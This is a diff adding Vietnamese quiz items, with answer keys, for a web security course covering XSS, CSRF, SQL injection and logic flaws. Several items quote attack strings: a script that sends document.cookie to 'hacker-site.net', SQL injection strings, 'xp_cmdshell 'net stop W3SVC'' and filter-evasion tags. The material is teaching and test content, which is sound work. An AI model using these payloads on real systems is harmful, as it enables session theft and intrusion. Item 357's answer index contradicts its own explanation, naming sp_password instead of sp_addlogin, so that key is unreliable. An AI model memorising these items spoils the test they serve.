@@ -4844,5 +4844,4453 @@
     ],
     "type": "MSQ",
     "explanation": "GT tr.154: cả 4 phương án đều nằm trong '5 điều không nên làm'."
+  },
+  {
+    "id": 331,
+    "chapter": "Chương 1",
+    "question": "Mã trạng thái đáp ứng 404 của máy chủ web tương ứng với:",
+    "options": [
+      "lỗi không tìm thấy file/dữ liệu",
+      "lỗi cấm truy nhập",
+      "lỗi yêu cầu xác thực người dùng",
+      "lỗi xử lý scripts trên máy chủ"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C1 tr.16 (GT tr.17): \"404: lỗi không tìm thấy file/dữ liệu\""
+  },
+  {
+    "id": 332,
+    "chapter": "Chương 1",
+    "question": "Trong dạng thông dụng của URL scheme://domain:port/path?query_string#fragment_id, ký tự nào được dùng để ngăn cách các cặp tên biến=giá trị trong chuỗi truy vấn?",
+    "options": [
+      "Ký tự và (&)",
+      "Ký tự thăng (#)",
+      "Ký tự chấm phẩy (;)",
+      "Ký tự hỏi chấm (?)"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C1 tr.18 (GT tr.18): \"?query_string: chuỗi truy vấn, gồm một hoặc một số cặp tên biến=giá trị. Ký tự và (&) được dùng để ngăn cách các cặp\""
+  },
+  {
+    "id": 333,
+    "chapter": "Chương 1",
+    "question": "Trong URL dạng scheme://domain:port/path?query_string#fragment_id, thành phần fragment_id là:",
+    "options": [
+      "một chuỗi truy vấn gồm các cặp tên biến=giá trị",
+      "số hiệu cổng dịch vụ của máy chủ web",
+      "đường dẫn đến tên file/trang",
+      "một tên liên kết định vị đoạn trong trang"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C1 tr.18 (GT tr.18): \"fragment_id: một tên liên kết định vị đoạn trong trang\""
+  },
+  {
+    "id": 334,
+    "chapter": "Chương 1",
+    "question": "Theo bảng so sánh Session và Cookie, dung lượng lưu trữ tối đa của một Cookie là:",
+    "options": [
+      "1KB",
+      "4KB",
+      "64KB",
+      "128MB"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C1 tr.23 (không có trong GT): \"Dung lượng lưu trữ … Tối đa là 4KB\" (trích bảng so sánh Session/Cookie)"
+  },
+  {
+    "id": 335,
+    "chapter": "Chương 1",
+    "question": "Về khả năng bảo mật: dữ liệu của session được lưu ở ... nên rất khó can thiệp hay sửa đổi; dữ liệu của cookie được lưu ở ... nên rất dễ bị xâm nhập và sửa đổi.",
+    "options": [
+      "máy chủ / máy chủ proxy",
+      "thiết bị của người dùng / máy chủ",
+      "máy chủ CSDL / máy chủ web",
+      "máy chủ / thiết bị của người dùng"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C1 tr.23 (không có trong GT): \"Dữ liệu của session được lưu ở máy chủ nên rất khó can thiệp hay sửa đổi … Dữ liệu của cookie được lưu ở thiết bị của người dùng nên rất dễ bị xâm nhập và sửa đổi\" (trích bảng so sánh Session/Cookie)"
+  },
+  {
+    "id": 336,
+    "chapter": "Chương 1",
+    "question": "Theo bài giảng, để phòng chống rò rỉ dữ liệu nhạy cảm, mật khẩu nên được lưu bằng:",
+    "options": [
+      "các hàm băm 2 chiều (SHA)",
+      "mã hóa Base64",
+      "mã hóa khóa đối xứng 2 chiều",
+      "các hàm băm 1 chiều (SHA)"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C1 tr.42 (không có trong GT): \"Mật khẩu Nên dùng các hàm băm 1 chiều (SHA)\""
+  },
+  {
+    "id": 337,
+    "chapter": "Chương 1",
+    "question": "Tuần tự hoá (serialization) là quá trình:",
+    "options": [
+      "chuyển chuỗi byte thành đối tượng",
+      "chuyển chuỗi byte thành chuỗi băm",
+      "chuyển đối tượng thành chuỗi byte",
+      "chuyển đối tượng thành tài liệu XML"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C1 tr.48 (GT tr.24): \"Tuần tự hoá là quá trình chuyển đối tượng thành chuỗi byte\""
+  },
+  {
+    "id": 338,
+    "chapter": "Chương 1",
+    "question": "Ví dụ đưa ID của phiên lên URL mà không có mã hóa (http://www.error-site.com/test.aspx?session_id=12345) minh họa lỗ hổng nào trong Top 10 OWASP 2017?",
+    "options": [
+      "Lỗi xử lý các thành phần XML bên ngoài",
+      "Giải tuần tự hoá không an toàn",
+      "Xác thực và quản lý phiên yếu",
+      "Rò rỉ dữ liệu nhạy cảm"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C1 tr.41 (GT tr.23): \"VD: đưa ID của phiên lên URL mà không có mã hóa, kiểm tra: http://www.error-site.com/test.aspx?session_id=12345\""
+  },
+  {
+    "id": 339,
+    "chapter": "Chương 1",
+    "question": "Đâu KHÔNG phải là một trường hợp khai thác lỗi XXE được nêu trong bài giảng?",
+    "options": [
+      "Lỗ hổng bảo mật trong mã chương trình",
+      "Lỗ hổng trong ánh xạ token sang phiên",
+      "Lỗ hổng bảo mật trong tích hợp hệ thống",
+      "Lỗ hổng bảo mật trong các thành phần phụ thuộc"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C1 tr.43 (GT tr.23): \"Các trường hợp khai thác lỗi XXE có thể gồm: … Lỗ hổng bảo mật trong mã chương trình; Lỗ hổng bảo mật trong các thành phần phụ thuộc; Lỗ hổng bảo mật trong tích hợp hệ thống.\""
+  },
+  {
+    "id": 340,
+    "chapter": "Chương 2",
+    "question": "Tấn công XSS xuất hiện từ khi trình duyệt bắt đầu hỗ trợ JavaScript, khi đó được gọi là ... trên trình duyệt Netscape.",
+    "options": [
+      "LiveScript",
+      "JScript",
+      "ActionScript",
+      "VBScript"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.4 (không có trong GT): \"Xuất hiện từ khi trình duyệt bắt đầu hỗ trợ JavaScript (gọi là LiveScript – trên trình duyệt Netscape)\""
+  },
+  {
+    "id": 341,
+    "chapter": "Chương 2",
+    "question": "Thực tế, có thể thực hiện tấn công bằng chèn mã HTML mà không cần ... và không cần ...",
+    "options": [
+      "mã JavaScript / cookie",
+      "trình duyệt / máy chủ web",
+      "mã HTML / liên miền",
+      "mã JavaScript / liên miền"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.5 (không có trong GT): \"Thực tế, có thể thực hiện tấn công bằng chèn mã HTML mà không cần mã JavaScript và không cần liên miền.\""
+  },
+  {
+    "id": 342,
+    "chapter": "Chương 2",
+    "question": "Trong kịch bản tấn công Reflected XSS, đoạn mã var i=new Image; i.src='http://hacker-site.net/'+document.cookie; có tác dụng:",
+    "options": [
+      "hiển thị toàn bộ cookie của phiên trên một pop-up",
+      "xóa cookie phiên làm việc của người dùng",
+      "tải một ảnh chứa mã độc từ site của hacker về máy nạn nhân",
+      "thực hiện request đến site của hacker với tham số là cookie người dùng"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.25 (GT tr.34): \"var i=new Image; i.src=‘http://hacker-site.net/’+document.cookie; Dòng lệnh trên bản chất thực hiện request đến site của hacker với tham số là cookie người dùng\""
+  },
+  {
+    "id": 343,
+    "chapter": "Chương 2",
+    "question": "Dạng tấn công XSS dựa trên DOM liên quan đến việc sử dụng các trang web trên hệ thống file cục bộ của người dùng còn được gọi là:",
+    "options": [
+      "tấn công liên miền (cross-domain attacks)",
+      "tấn công liên vùng (cross-zone attacks)",
+      "tấn công ánh xạ lại DNS (DNS rebinding)",
+      "tấn công liên site (cross-site attacks)"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.28 (GT tr.35): \"Lỗi XSS cho phép mã script ở xa của kẻ tấn công được thực hiện với quyền của người dùng cục bộ; Đây còn được gọi là tấn công liên vùng (cross-zone attacks).\""
+  },
+  {
+    "id": 344,
+    "chapter": "Chương 2",
+    "question": "Các thư viện chuẩn đã được test kỹ để thoát khỏi XSS được nêu trong bài giảng là:",
+    "options": [
+      "AntiXSS của OWASP và ESAPI của Microsoft",
+      "OWASP CSRF Guard và .Net CSRF Guard",
+      "ESAPI của OWASP và AntiXSS của Microsoft",
+      "ESAPI của OWASP và .Net CSRF Guard của Microsoft"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.38 (GT tr.38): \"Nên sử dụng các thư viện chuẩn đã được test kỹ để thoát khỏi XSS: ESAPI cung cấp bởi OWASP; AntiXSS cung cấp bởi Microsoft\""
+  },
+  {
+    "id": 345,
+    "chapter": "Chương 2",
+    "question": "Tấn công XSS gây ngừng hoạt động của trang MySpace.com vào năm 2005 do user ... thực hiện, sử dụng kỹ thuật ...",
+    "options": [
+      "Samy / JSON",
+      "Mallory / Ajax",
+      "Mallory / JSON",
+      "Samy / Ajax"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.41 (GT tr.38): \"Trong khoảng 1h, Samy đã có gần 1 triệu Friend nhờ tấn công XSS. Sử dụng kỹ thuật Ajax (Asynchronous JavaScript and XML).\""
+  },
+  {
+    "id": 346,
+    "chapter": "Chương 2",
+    "question": "Đâu là phát biểu đúng về tấn công thay đổi ảo hình thức/nội dung trang web (Virtual defacement)?",
+    "options": [
+      "Bản thân trang web trên hệ thống nạn nhân không bị thay đổi",
+      "Kẻ tấn công sửa trực tiếp các file trang web trên máy chủ nạn nhân",
+      "Đích thường là trình duyệt của người dùng cá nhân",
+      "Kẻ tấn công ánh xạ lại tên miền sang máy chủ của chúng"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.44 (GT tr.39): \"Lợi dụng lỗi ở một số trang, kẻ tấn công đưa thêm nội dung, mã HTML làm cho trang hiện thị theo mong muốn của chúng; … Bản thân trang web trên hệ thống nạn nhân không bị thay đổi.\""
+  },
+  {
+    "id": 347,
+    "chapter": "Chương 2",
+    "question": "Đâu KHÔNG phải là kỹ thuật vượt qua các bộ lọc XSS được nêu trong bài giảng?",
+    "options": [
+      "Sử dụng chuỗi đồng bộ cho mỗi thao tác",
+      "Dùng kiểu chữ hoa – thường lẫn lộn: <ScRiPt>",
+      "Thêm dấu cách ở cuối thẻ: <script >",
+      "Đưa script vào dữ liệu của nhiều trường kết hợp"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.52 (GT tr.41): \"Do các bộ lọc thường lọc thẻ <script> → có thể sử dụng thêm dấu cách ở cuối để tránh lọc: <script > Có thể dùng kiểu chữ hoa – thường lẫn lộn: <ScRiPt>\""
+  },
+  {
+    "id": 348,
+    "chapter": "Chương 2",
+    "question": "Bảng kê các thủ thuật XSS (XSS Cheat Sheet) ban đầu được đăng tải bởi ..., sau đó được chuyển giao cho dự án OWASP với tên mới là ...",
+    "options": [
+      "Samy / XSS Prevention Cheat Sheet",
+      "RSnake / XSS Prevention Cheat Sheet",
+      "Samy / XSS Filter Evasion Cheat Sheet",
+      "RSnake / XSS Filter Evasion Cheat Sheet"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.57 (GT tr.42): \"Ban đầu các kỹ thuật đánh lừa XSS (XSS Cheat Sheet) được đăng tải bởi RSnake … Sau đó nó được chuyển giao cho dự án OWASP để phổ biến rộng rãi với tên mới (XSS Filter Evasion Cheat Sheet)\""
+  },
+  {
+    "id": 349,
+    "chapter": "Chương 2",
+    "question": "Trong kịch bản tấn công CSRF, để Alice không nhận ra việc chuyển tiền qua việc mở URL, Maria giấu URL vào:",
+    "options": [
+      "một ảnh rất nhỏ (width=\"1\" height=\"1\")",
+      "một trường ẩn của form đăng nhập",
+      "một thẻ <script> nhúng trong email",
+      "cookie của phiên làm việc"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.61 (GT tr.43): \"Tuy nhiên, do Alice có thể nhận ra việc chuyển tiền qua việc mở URL, Maria có thể giấu URL vào một ảnh rất nhỏ\""
+  },
+  {
+    "id": 350,
+    "chapter": "Chương 2",
+    "question": "Trong chuỗi chèn mã SQL aaaa' OR 1=1--, ký hiệu (--) có tác dụng:",
+    "options": [
+      "ngăn cách các lệnh SQL với nhau",
+      "đóng chuỗi ký tự của trường username",
+      "biến phần lệnh sau nó thành ghi chú, không được thực hiện",
+      "làm cho điều kiện WHERE luôn đúng"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.68 (GT tr.45): \"phần kiểm tra mật khẩu đã bị loại bỏ bởi ký hiệu (--): phần lệnh sau ký hiệu (--) được coi là ghi chú và không được thực hiện.\""
+  },
+  {
+    "id": 351,
+    "chapter": "Chương 2",
+    "question": "Kẻ tấn công có thể chèn thêm lệnh DELETE sau lệnh tìm kiếm sản phẩm do SQL server cho phép chạy nhiều lệnh SQL và dùng dấu ... để ngăn cách các lệnh.",
+    "options": [
+      "nháy đơn (')",
+      "chấm phẩy (;)",
+      "phẩy (,)",
+      "gạch ngang kép (--)"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.77 (GT tr.46): \"Sở dĩ kẻ tấn công có thể làm được điều này do SQL server cho phép chạy nhiều lệnh SQL và dùng dấu ; để ngăn cách các lệnh.\""
+  },
+  {
+    "id": 352,
+    "chapter": "Chương 2",
+    "question": "Để tìm số trường (số cột) của câu truy vấn hiện tại khi khai thác lỗi chèn mã SQL, có thể sử dụng:",
+    "options": [
+      "UNION [ALL] SELECT hoặc GROUP BY <column_number>",
+      "ORDER BY hoặc HAVING <column_number>",
+      "UNION [ALL] SELECT hoặc ORDER BY <column_number>",
+      "GROUP BY hoặc HAVING <column_number>"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.80 (GT tr.46): \"Tìm số trường (số cột) của câu truy vấn hiện tại. Sử dụng 1 trong 2 cách: Sử dụng lệnh UNION [ALL] SELECT … Sử dụng ORDER BY <column_number> để tìm số trường\""
+  },
+  {
+    "id": 353,
+    "chapter": "Chương 2",
+    "question": "Để lấy thông tin về máy chủ CSDL khi khai thác lỗi chèn mã SQL, tin tặc đưa ... vào union select.",
+    "options": [
+      "@@version hoặc version()",
+      "@@identity hoặc identity()",
+      "@@servername hoặc server()",
+      "sys.objects hoặc sys.columns"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.80 (GT tr.46): \"Sử dụng @@version hoặc version() tùy theo phiên bản máy chủ CSDL đưa vào union select để lấy thông tin về máy chủ CSDL\""
+  },
+  {
+    "id": 354,
+    "chapter": "Chương 2",
+    "question": "Trong chuỗi chèn mã union select name, object_id from sys.objects where type='u', giá trị 'u' biểu thị:",
+    "options": [
+      "kiểu bảng do người dùng tạo",
+      "kiểu thủ tục do người dùng tạo",
+      "kiểu bảng chứa danh sách người dùng (users)",
+      "kiểu bảng hệ thống của CSDL"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.81 (không có trong GT): \"Bảng sys.objects chứa danh sách các bảng kèm thuộc tính; 'u' là kiểu bảng do người dùng tạo\""
+  },
+  {
+    "id": 355,
+    "chapter": "Chương 2",
+    "question": "Thủ tục hệ mở rộng nào của MS SQL cho phép gửi email từ CSDL?",
+    "options": [
+      "sp_addlogin",
+      "xp_cmdshell",
+      "sp_send_dbmail",
+      "xp_sendmail_db"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.84 (GT tr.47): \"sp_send_dbmail: cho phép gửi email từ CSDL.\""
+  },
+  {
+    "id": 356,
+    "chapter": "Chương 2",
+    "question": "Câu lệnh EXEC xp_cmdshell 'net stop W3SVC' được tin tặc chèn vào có tác dụng:",
+    "options": [
+      "tắt máy chủ chạy CSDL",
+      "liệt kê các file thực thi trên máy chủ",
+      "dừng hoạt động máy chủ web",
+      "dừng hoạt động máy chủ CSDL"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.84 (GT tr.47): \"EXEC xp_cmdshell 'net stop W3SVC' → dừng hoạt động máy chủ web\""
+  },
+  {
+    "id": 357,
+    "chapter": "Chương 2",
+    "question": "Nếu có quyền của người quản trị CSDL, tin tặc có thể dùng lệnh nào để tạo 1 tài khoản mới trên MS SQL?",
+    "options": [
+      "sp_send_dbmail <username>",
+      "sp_addlogin <username> <password>",
+      "DROP DATABASE <tên CSDL>",
+      "sp_password <password>"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.85 (GT tr.47): \"Tạo 1 tài khoản mới: sp_addlogin <username> <password>\""
+  },
+  {
+    "id": 358,
+    "chapter": "Chương 2",
+    "question": "Để phòng chống chèn mã SQL, không dùng user ... (MS-SQL) hoặc ... (MySQL) làm user truy cập dữ liệu.",
+    "options": [
+      "admin / root",
+      "sa / root",
+      "sa / admin",
+      "root / sa"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.89 (GT tr.48): \"Ví dụ: không dùng user sa (MS-SQL) hoặc root (MySQL) làm user truy cập dữ liệu. Chỉ dùng các user này cho mục đích quản trị.\""
+  },
+  {
+    "id": 359,
+    "chapter": "Chương 2",
+    "question": "SQLmap là một công cụ mã mở miễn phí được viết bằng ngôn ngữ:",
+    "options": [
+      "C++",
+      "Python",
+      "Java",
+      "Perl"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.90 (GT tr.48): \"SQLmap (có thể tải từ trang sqlmap.org) là một công cụ mã mở miễn phí viết bằng Python\""
+  },
+  {
+    "id": 360,
+    "chapter": "Chương 2",
+    "question": "Trong tấn công vét cạn (Brute force), nếu hệ thống đăng nhập trả về thông báo lỗi \"Invalid password\", kẻ tấn công biết rằng:",
+    "options": [
+      "sai cả username và password",
+      "chỉ sai password, còn username đã đúng",
+      "tài khoản đã bị khóa do đăng nhập sai nhiều lần",
+      "chỉ sai username, còn password đã đúng"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.96 (GT tr.49): \"Invalid password → chỉ sai password, còn username đã đúng\""
+  },
+  {
+    "id": 361,
+    "chapter": "Chương 2",
+    "question": "Công cụ nghe trộm nào là plug-in đính vào trình duyệt?",
+    "options": [
+      "Tcpdump",
+      "Pcap/Wincap",
+      "Wireshark",
+      "Firesheep"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.97 (GT tr.49): \"Firesheep plugin (http://codebutler.github.com/firesheep/): plug-in đính vào trình duyệt.\""
+  },
+  {
+    "id": 362,
+    "chapter": "Chương 2",
+    "question": "Phương pháp khởi tạo lại mật khẩu nào không nên dùng do dễ bị nghe trộm?",
+    "options": [
+      "Yêu cầu người dùng xác thực lại trước khi đổi mật khẩu",
+      "Gửi password ở dạng rõ cho người dùng qua email",
+      "Gửi 1 link có giới hạn thời gian sống vào hộp thư người dùng",
+      "Xác thực bằng các câu hỏi an ninh và thông tin cá nhân"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.100 (GT tr.49): \"Gửi password ở dạng rõ cho người dùng qua email: không nên dùng do dễ bị nghe trộm\""
+  },
+  {
+    "id": 363,
+    "chapter": "Chương 2",
+    "question": "Theo ví dụ về sử dụng ngưỡng, nếu 1 user đăng nhập sai 3 lần từ 1 địa chỉ IP trong vòng 10 phút thì tài khoản bị khóa trong:",
+    "options": [
+      "10 phút",
+      "30 phút",
+      "1 giờ",
+      "1 ngày"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.107 (GT tr.52): \"Nếu 1 user đăng nhập sai 3 lần từ 1 địa chỉ IP trong vòng 10 phút → khóa trong 1 giờ.\""
+  },
+  {
+    "id": 364,
+    "chapter": "Chương 2",
+    "question": "Nhập thẻ giảm giá (coupon) nhiều lần để được giảm giá nhiều hơn là ví dụ của dạng tấn công nào?",
+    "options": [
+      "Các mẫu thiết kế không an toàn",
+      "Lạm dụng lưu trình xử lý (workflows)",
+      "Khai thác các lỗi trong chính sách và áp dụng",
+      "Các lỗi cài đặt mã hóa"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.111 (GT tr.53): \"Lưu trình xử lý có thể bị làm dụng theo nhiều cách khác nhau, như nhập thẻ giảm giá (coupon) nhiều lần để được giảm giá nhiều hơn\""
+  },
+  {
+    "id": 365,
+    "chapter": "Chương 2",
+    "question": "Kẻ tội phạm chỉ chuyển 9.800 USD nhiều lần từ các địa điểm khác nhau để tránh quy định lưu giao dịch từ 10.000 USD là ví dụ của:",
+    "options": [
+      "Lạm dụng lưu trình xử lý (workflows)",
+      "Khai thác các lỗi trong chính sách và áp dụng",
+      "Kiểm tra cấp quyền không đầy đủ",
+      "Chuẩn hóa sai và cú pháp đồng nghĩa"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.113 (GT tr.53): \"chính phủ Mỹ yêu cầu tất cả các tổ chức tài chính ngân hàng phải lưu lại các giao dịch có giá trị từ 10.000 USD trở lên … Kẻ tội phạm có thể chỉ chuyển 9.800 USD và chuyển nhiều lần từ các địa điểm khác nhau để tránh giới hạn trên.\""
+  },
+  {
+    "id": 366,
+    "chapter": "Chương 2",
+    "question": "Phần mềm bầu chọn trực tuyến của tạp chí Times bị tấn công do giá trị salt lại được nhúng trong ...",
+    "options": [
+      "cookie của trình duyệt và kiểm tra bên client",
+      "chuỗi truy vấn của URL và kiểm tra bên server",
+      "mã JavaScript và kiểm tra bên server",
+      "chương trình Flash và kiểm tra bên client"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.118 (không có trong GT): \"Vấn đề đối phần mềm bầu chọn của Time là giá trị salt lại được nhúng trong chương trình Flash và kiểm tra bên client.\""
+  },
+  {
+    "id": 367,
+    "chapter": "Chương 2",
+    "question": "Trong ví dụ về kiểm tra cấp quyền không đầy đủ, người dùng A bị hủy quyền admin nhưng vẫn có quyền admin cho đến khi:",
+    "options": [
+      "anh ta kết thúc phiên làm việc",
+      "cookie của trình duyệt hết hạn",
+      "người quản trị khởi động lại máy chủ",
+      "anh ta đổi mật khẩu"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.122 (GT tr.55): \"A vẫn có quyền admin cho đến khi anh ta kết thúc phiên làm việc.\""
+  },
+  {
+    "id": 368,
+    "chapter": "Chương 2",
+    "question": "Đâu KHÔNG phải là ngôn ngữ/công cụ bị tổn thương khi xử lý dữ liệu trộn mã được nêu trong bài giảng?",
+    "options": [
+      "XPath",
+      "Apache Struts",
+      "DNSSEC",
+      "LDAP"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.124 (GT tr.55): \"Nhiều ngôn ngữ/công cụ bị tổn thương khi xử lý dữ liệu trộn mã: Apache Struts; XPath; LDAP; JSON.\""
+  },
+  {
+    "id": 369,
+    "chapter": "Chương 2",
+    "question": "Năm 2005, trình cắm nào của Firefox cho phép một trang web độc hại đọc toàn bộ các file của máy tính người dùng?",
+    "options": [
+      "HTTPS Everywhere",
+      "Greasemonkey",
+      "Firesheep",
+      "NoScript"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.139 (GT tr.58): \"Năm 2005, một trình cắm của Firefox có tên Greasemonkey cho phép một trang web độc hại đọc toàn bộ các file của máy tính người dùng.\""
+  },
+  {
+    "id": 370,
+    "chapter": "Chương 2",
+    "question": "Bộ công cụ nào cung cấp một tập các tiện ích cho phép giả mạo các gói tin, có thể giả mạo địa chỉ IP và một số thuộc tính của gói tin?",
+    "options": [
+      "SQLmap",
+      "Tcpdump",
+      "dsniff",
+      "Wireshark"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.141 (không có trong GT): \"Giả mạo: bộ công cụ dsniff ( http://monkey.org/~dugsong/dsniff/) cung cấp một tập các tiện ích cho phép giả mạo các gói tin.\""
+  },
+  {
+    "id": 371,
+    "chapter": "Chương 2",
+    "question": "Trình cắm nào có khả năng chống lại các loại tấn công XSS, CSRF và clickjacking khá hiệu quả?",
+    "options": [
+      "Firesheep",
+      "Greasemonkey",
+      "HTTPS Everywhere",
+      "NoScript"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.149 (GT tr.60): \"Trình cắm NoScript (http://noscript.net/) có khả năng chống lại các loại tấn công XSS, CSRF và clickjacking khá hiệu quả.\""
+  },
+  {
+    "id": 372,
+    "chapter": "Chương 2",
+    "question": "Trong case-study đánh lừa tính năng đổi mật khẩu, hệ thống coi người dùng là admin khi:",
+    "options": [
+      "trường mật khẩu mới rỗng",
+      "tên truy nhập là admin",
+      "trường mật khẩu hiện tại rỗng",
+      "mật khẩu mới trùng mật khẩu hiện tại"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.156 (GT tr.61): \"Khi mật khẩu hiện tại rỗng, hệ thống coi người dùng là admin và cho phép đổi mật khẩu.\""
+  },
+  {
+    "id": 373,
+    "chapter": "Chương 2",
+    "question": "Trong case-study tấn công tính năng đặt hàng, tin tặc có thể mua hàng bằng cách thực hiện Bước 1, 2, bỏ qua Bước ... và chuyển thẳng sang Bước 4.",
+    "options": [
+      "3 – Nhập thông tin giao hàng",
+      "2 – Xác nhận đơn hàng",
+      "2 – Nhập thông tin thanh toán",
+      "3 – Nhập thông tin thanh toán"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.158 (GT tr.62): \"Tin tặc có thể mua hàng bằng cách thực hiện Bước 1, 2, bỏ qua Bước 3 Nhập thông tin thanh toán và chuyển thẳng sang Bước 4.\""
+  },
+  {
+    "id": 374,
+    "chapter": "Chương 2",
+    "question": "Lỗi trong case-study tấn công tính năng mua bảo hiểm trực tuyến xuất phát từ giả thiết việc xử lý các yêu cầu được thực hiện bởi:",
+    "options": [
+      "một hàm dùng chung cho tất cả các bước",
+      "mã JavaScript bên trình duyệt",
+      "nhân viên xét duyệt ở từng bước",
+      "một thủ tục CSDL riêng cho từng bước"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.161 (không có trong GT): \"Việc xử lý các yêu cầu được thực hiện bởi một hàm dùng chung cho tất cả các bước và kết quả được cập nhật vào trạng thái các bước\""
+  },
+  {
+    "id": 375,
+    "chapter": "Chương 2",
+    "question": "Trong case-study xóa các bản ghi logs, người quản trị ác tính xóa logs mà không để lại dấu vết bằng cách:",
+    "options": [
+      "tạo tài khoản mới, gán tất cả quyền của mình cho nó, rồi dùng tài khoản mới thực hiện thao tác và xóa logs",
+      "dùng chính tài khoản của mình xóa logs rồi đổi tên tài khoản",
+      "tắt tính năng ghi logs trước khi thực hiện thao tác",
+      "chèn mã SQL để xóa bảng logs trong CSDL"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C2 tr.172 (không có trong GT): \"Đăng nhập sử dụng tài khoản của mình; Tạo một tài khoản mới; Gán tất cả quyền truy nhập của mình cho tài khoản mới; Sử dụng tài khoản mới để thực hiện các thao tác không được phép; Sử dụng tài khoản mới để xóa hết các logs của các bước trước\""
+  },
+  {
+    "id": 376,
+    "chapter": "Chương 3",
+    "question": "Trong mục đích của điều khiển truy nhập, tính toàn vẹn (Integrity) đảm bảo:",
+    "options": [
+      "dữ liệu không bị sửa đổi bởi các bên không có đủ thẩm quyền",
+      "chỉ những người có thẩm quyền mới có khả năng truy nhập vào dữ liệu và hệ thống",
+      "người dùng không thể chối bỏ các thao tác đã thực hiện",
+      "dịch vụ đáp ứng nhanh/kịp thời cho người dùng hợp pháp"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.5 (GT tr.72): \"Tính toàn vẹn (Integrity): đảm bảo dữ liệu không bị sửa đổi bởi các bên không có đủ thẩm quyền.\""
+  },
+  {
+    "id": 377,
+    "chapter": "Chương 3",
+    "question": "Trong Basic access authentication, khi nhận được yêu cầu truy nhập tài nguyên được bảo vệ, máy chủ gửi phản hồi yêu cầu xác thực với mã:",
+    "options": [
+      "400",
+      "401",
+      "402",
+      "403"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.12 (GT tr.73): \"Khi nhận được yêu cầu truy nhập, máy chủ gửi phản hồi yêu cầu xác thực (mã 401)\""
+  },
+  {
+    "id": 378,
+    "chapter": "Chương 3",
+    "question": "Trong Basic access authentication, trình duyệt ghép username và password thành dạng ..., mã hóa bằng ... và đưa vào Authentication header.",
+    "options": [
+      "username:password / MD5",
+      "username@password / base64",
+      "username@password / MD5",
+      "username:password / base64"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.13 (GT tr.73): \"trình duyệt tạo thông điệp trả lời, ghép username và password thành dạng username:password, mã hóa bằng base64 và đưa vào Authentication header\""
+  },
+  {
+    "id": 379,
+    "chapter": "Chương 3",
+    "question": "Để đảm bảo an toàn cho xác thực dựa trên mật khẩu, không lưu mật khẩu ở dạng rõ mà nên dùng dạng ... chứ không phải dạng ...",
+    "options": [
+      "băm / mã hóa base64",
+      "băm / mã hóa sử dụng khóa",
+      "mã hóa sử dụng khóa / băm",
+      "mã hóa base64 / băm"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C3 tr.22 (GT tr.76): \"Không lưu mật khẩu ở dạng rõ (nên dùng dạng băm mà ko phải là dạng mã hóa sử dụng khóa)\""
+  },
+  {
+    "id": 380,
+    "chapter": "Chương 3",
